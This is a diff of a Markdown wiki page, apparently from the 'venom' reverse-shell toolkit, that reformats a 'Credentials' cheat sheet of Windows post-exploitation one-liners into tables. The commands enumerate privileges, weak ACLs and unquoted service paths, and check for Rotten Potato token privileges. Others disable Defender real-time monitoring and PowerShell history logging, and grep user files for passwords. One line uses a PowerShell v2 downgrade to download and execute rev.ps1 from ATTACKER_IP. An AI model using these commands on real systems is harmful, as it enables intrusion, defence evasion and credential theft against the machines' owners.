@@ -491,61 +491,118 @@
 
 ### :octocat: Credentials
 
-⭕ List User Tokens 🔑 **Privileges:** UserLand
+
+|Description|Privileges|Interpreter|
+|---|---|---|
+|List User Tokens|🚶 UserLand|cmd or powershell|
 
     whoami /priv
 
-⭕ List Host Groups Available (SID) 🔑 **Privileges:** UserLand
+<br /><br />
+
+|Description|Privileges|Interpreter|
+|---|---|---|
+|List Host Groups Available (SID)|🚶 UserLand|powershell|
 
     Get-LocalUser|Select-Object -Property Name,SID,Enabled,PasswordRequired,LastLogon|ft
 
-⭕ List Host Folder Permissions 🔑 **Privileges:** UserLand
+<br /><br />
+
+|Description|Privileges|Interpreter|
+|---|---|---|
+|List Host Folder Permissions|🚶 UserLand|powershell|
 
     Get-Acl $Env:PROGRAMFILES
 
-⭕ List Host Folder Permissions 🔑 **Privileges:** UserLand
+<br /><br />
+
+|Description|Privileges|Interpreter|
+|---|---|---|
+|List Host Folder Permissions|🚶 UserLand|cmd|
 
     icacls "$Env:PROGRAMFILES"
 
-⭕ List folders with 'Everyone' Permissions 🔑 **Privileges:** UserLand
+<br /><br />
+
+|Description|Privileges|Interpreter|
+|---|---|---|
+|List folders with 'Everyone' Permissions|🚶 UserLand|powershell|
 
     Get-ChildItem "C:\Program Files*", "C:\Program Files (x86)*" | % { try { Get-Acl $_ -EA SilentlyContinue | Where {($_.Access|select -ExpandProperty IdentityReference) -match "Everyone"} } catch {}}
 
-⭕ List Host Unquoted Service Paths. 🔑 **Privileges:** UserLand
+<br /><br />
 
-    gwmi -class Win32_Service -Property Name, DisplayName, PathName, StartMode|Where {$_.StartMode -eq "Auto" -and $_.PathName -notlike "C:\Windows\*" -and $_.PathName -notlike '"*"'} | Select PathName,DisplayName,Name
+|Description|Privileges|Interpreter|
+|---|---|---|
+|List Host Unquoted Service Paths.|🚶 UserLand|powershell|
 
-⭕ List Folder(s) Weak Permissions Recursive. 🔑 **Privileges:** UserLand
+    gwmi -class Win32_Service -Property Name, DisplayName, PathName, StartMode|Where {$_.StartMode -eq "Auto" -and $_.PathName -notlike "C:\Windows\*" -and $_.PathName -notlike '"*"'}|Select PathName,DisplayName,Name
+
+<br /><br />
+
+|Description|Privileges|Interpreter|
+|---|---|---|
+|List Folder(s) Weak Permissions Recursive.|🚶 UserLand|cmd + powershell|
 
     icacls $env:programfiles\* > $env:tmp\WeakDirs.txt;$check_ACL = get-content $env:tmp\WeakDirs.txt|findstr /I /C:"Everyone:"|findstr "(F) (R) (W)";If($check_ACL){Get-Content $env:tmp\WeakDirs.txt;remove-item $env:tmp\WeakDirs.txt -Force}
 
-⭕ Search for Rotten Potato Vulnerability. 🔑 **Privileges:** UserLand
+<br /><br />
+
+|Description|Privileges|Interpreter|
+|---|---|---|
+|Search for Rotten Potato Vulnerability.|🚶 UserLand|cmd + powershell|
 
     cmd /R whoami /priv|findstr /i /C:"SeImpersonatePrivilege" /C:"SeAssignPrimaryPrivilege" /C:"SeTcbPrivilege" /C:"SeBackupPrivilege" /C:"SeRestorePrivilege" /C:"SeCreateTokenPrivilege" /C:"SeLoadDriverPrivilege" /C:"SeTakeOwnershipPrivilege" /C:"SeDebugPrivileges" > dellog.txt;$check_ACL = get-content dellog.txt|findstr /i /C:"Enabled";If($check_ACL){echo "[i] Rotten Potato Vulnerable Settings Found [Enabled] ..`n" > test.txt;Get-Content test.txt;Remove-Item test.txt -Force;Get-Content dellog.txt;remove-item dellog.txt -Force}Else{echo "[i] Rotten Potato not found in current system .."}
 
-⭕ Check reverse tcp shell privileges 🔑 **Privileges:** UserLand
+<br /><br />
+
+|Description|Privileges|Interpreter|
+|---|---|---|
+|Check reverse tcp shell privileges|🚶 UserLand|powershell|
 
     $IsClientAdmin = [bool](([System.Security.Principal.WindowsIdentity]::GetCurrent()).groups -match "S-1-5-32-544");If($IsClientAdmin){echo "[i] Running under Administrator Privileges .."}Else{write-host "[i] Running under UserLand Privileges .."}
 
-⭕ Disable AV Real time Monitoring 🔑 **Privileges:** UserLand
+<br /><br />
+
+|Description|Privileges|Interpreter|
+|---|---|---|
+|Disable AV Real time Monitoring|🚶 UserLand|powershell|
 
     Set-MpPreference -DisableRealtimeMonitoring $True
 
-⭕ Disable PowerShell command logging 🔑 **Privileges:** UserLand
+<br /><br />
+
+|Description|Privileges|Interpreter|
+|---|---|---|
+|Disable PowerShell command logging|🚶 UserLand|powershell|
 
     Set-PSReadlineOption –HistorySaveStyle SaveNothing
 
-⭕ Search for paswords inside text (txt) or log (log) files recursive 🔑 **Privileges:** UserLand
+<br /><br />
+
+|Description|Privileges|Interpreter|
+|---|---|---|
+|Search for paswords inside text (txt) or log (log) files recursive|🚶 UserLand|cmd + powershell|
 
     cd $Env:USERPROFILE|findstr /s /I "passw" *.txt *.log >> $Env:TMP\passwd.txt;cd $Env:USERPROFILE|findstr /s /I "login" *.txt *.log >> $Env:TMP\passwd.txt;Get-Content $Env:TMP\passwd.txt;Remove-Item $Env:TMP\passwd.txt -Force
 
-⭕ Powershell Constrained Language Bypass 🔑 **Privileges:** UserLand
+<br /><br />
+
+|Description|Privileges|Interpreter|
+|---|---|---|
+|Powershell Constrained Language Bypass|🚶 UserLand|powershell|
 
     powershell -v 2 -command "IEX (New-Object Net.WebClient).DownloadString('http://ATTACKER_IP/rev.ps1')"
 
-⭕ Change execution policy for this session 🔑 **Privileges:** UserLand
+<br /><br />
+
+|Description|Privileges|Interpreter|
+|---|---|---|
+|Change execution policy for this session|🚶 UserLand|powershell|
 
     Set-ExecutionPolicy Bypass -Scope Process
+
+<br /><br />
 
 **[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#octocat-description)**<br />
 <br /><br />
